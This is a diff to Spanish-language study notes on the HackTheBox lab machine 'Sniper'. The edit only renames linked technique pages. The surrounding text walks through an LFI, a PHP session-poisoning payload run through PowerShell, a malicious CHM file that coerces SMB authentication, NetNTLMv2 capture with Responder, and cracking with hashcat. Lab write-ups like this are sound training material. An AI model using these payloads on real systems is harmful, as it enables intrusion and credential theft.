@@ -24,7 +24,7 @@ parámetro `lang` → **LFI** con ruta absoluta (`/blog?lang=/windows/win.ini`) 
 
 ## Foothold — LFI → session poisoning
 
-> **Técnica:** [[MOC - File inclusion]] · [[Path traversal - matriz de referencia]] · [[LFI a RCE - session poisoning]] · [[Command injection evasión - matriz de referencia]]
+> **Técnica:** [[MOC - File inclusion]] · [[Path traversal - matriz de referencia]] · [[LFI - de lectura a RCE]] · [[Command injection evasión - matriz de referencia]]
 >
 > 1. `?lang=../../..` falla, pero **ruta absoluta** funciona: `/blog?lang=/windows/win.ini`. LFI confirmado.
 > 2. **Session poisoning:** registro un user cuyo **nombre** es `<?=`powershell whoami`?>` (backticks = `shell_exec`); el username queda en `C:\Windows\TEMP\sess_<PHPSESSID>`. Incluyo ese archivo con el LFI → ejecuta.
@@ -45,7 +45,7 @@ parámetro `lang` → **LFI** con ruta absoluta (`/blog?lang=/windows/win.ini`) 
 
 ## Root — CHM malicioso → NetNTLMv2 del admin
 
-> **Técnica:** [[Enumeración de privesc Windows - matriz de referencia]] · [[Archivo CHM malicioso - coerción de NetNTLM]] · [[Responder - captura de NetNTLM]] · [[Cracking de hashes - matriz de referencia]]
+> **Técnica:** [[Enumeración de privesc Windows - matriz de referencia]] · [[Archivo CHM malicioso - coerción de NetNTLM]] · [[Envenenamiento de resolución de nombres]] · [[Cracking offline - matriz de referencia]]
 >
 > 1. Nota en `C:\Docs` indica que el admin revisa esa carpeta. Compilo un **CHM** con un `<img src=\\miIP\share\a.png>` (fuerza auth SMB al abrirse).
 > 2. `Responder` corriendo; copio el `.chm` a `C:\Docs`. Al abrirlo el admin → captura **NetNTLMv2**. `hashcat -m 5600 rockyou` → `butterfly!#1`.
@@ -55,7 +55,7 @@ parámetro `lang` → **LFI** con ruta absoluta (`/blog?lang=/windows/win.ini`) 
 
 ## Qué me llevo
 
-- [ ] Técnicas que alimenta este box → [[LFI a RCE - session poisoning]] · [[Reutilización de contraseñas]] · [[Archivo CHM malicioso - coerción de NetNTLM]] (`probado:` → fecha real **solo si lo corrí**, `contexto: htb-sniper`)
+- [ ] Técnicas que alimenta este box → [[LFI - de lectura a RCE]] · [[Reutilización de contraseñas]] · [[Archivo CHM malicioso - coerción de NetNTLM]] (`probado:` → fecha real **solo si lo corrí**, `contexto: htb-sniper`)
 - [ ] Candidato a zettel: **PHP session poisoning** — payload en dato guardado en `sess_<id>`, disparado por LFI. Enlace naranja arriba.
 - [ ] Candidato a zettel: **CHM malicioso** para coaccionar NetNTLMv2 de un usuario que lo abre (comparte familia con [[@htb-querier]] `xp_dirtree`). Enlace naranja arriba.
 
